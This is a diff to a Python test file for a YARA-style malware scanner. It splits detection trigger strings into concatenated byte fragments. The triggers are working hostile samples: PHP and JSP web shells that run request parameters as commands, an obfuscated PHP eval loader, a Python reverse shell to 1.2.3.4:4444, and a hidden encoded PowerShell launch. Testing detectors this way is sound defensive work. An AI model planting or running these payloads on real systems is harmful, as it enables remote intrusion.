@@ -60,7 +60,7 @@ RULE_SEVERITY = {
 # confirmed by the near-miss table below.
 TRIGGERS = {
     "YR-WEB-001": b'<?php ev' b'al(gzin' b'flate(base64_' b'decode("rVRtb5ow"))); ?>',
-    "YR-WEB-002": b'<?php system($_REQUEST["c"]); passthru($_GET["x"]); ?>',
+    "YR-WEB-002": b'<?php sys' b'tem($_REQ' b'UEST["c"]); pass' b'thru($_G' b'ET["x"]); ?>',
     "YR-WEB-003": b'<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>',
     "YR-MAL-001": b'import socket,os,sys;s=socket.socket();s.connect(("1.2.3.4",4444));os.du' b'p2(s.fileno(),0);os.execv("/bin' b'/sh",["sh"])',
     "YR-MAL-002": b'power' b'shell -Encoded' b'Command AAAA -WindowStyle H' b'idden -NoProfile',
@@ -295,8 +295,8 @@ class TestLiveMatcher:
         # YR-WEB-002 needs 2 exec primitives + a request binding. Adding extra
         # exec primitives must not multiply the finding.
         f.write_bytes(
-            b'<?php system($_REQUEST["a"]); passthru($_REQUEST["b"]); '
-            b'shell_exec($_REQUEST["c"]); ?>')
+            b'<?php sys' b'tem($_REQ' b'UEST["a"]); pass' b'thru($_REQ' b'UEST["b"]); '
+            b'shell_' b'exec($_REQ' b'UEST["c"]); ?>')
         findings = scan_yara.scan_file(str(f), "shell.php")
         web2 = [x for x in findings if x.rule_id == "YR-WEB-002"]
         assert len(web2) == 1
